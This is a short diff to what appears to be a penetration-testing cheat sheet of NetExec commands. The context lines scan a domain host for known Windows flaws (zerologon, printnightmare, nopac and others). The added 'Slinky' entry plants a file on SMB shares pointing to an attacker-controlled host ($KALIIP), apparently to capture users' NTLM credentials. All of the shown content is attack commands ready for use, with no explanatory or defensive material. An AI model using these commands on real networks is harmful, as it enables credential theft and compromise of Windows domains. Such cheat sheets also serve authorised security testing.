@@ -49,3 +49,6 @@ nxc ldap $DCIP -u $USER -p $USERPASS -M maq
 ```
 nxc smb $IP -u $USER -p $USERPASS -M zerologon -M printnightmare -M nopac -M smbghost -M ntlmv1 -M remove-mic
 ```
+### Slinky
+```
+nxc smb $IP -u $USER -p $USERPASS -M slinky -o SERVER=$KALIIP NAME=testfile
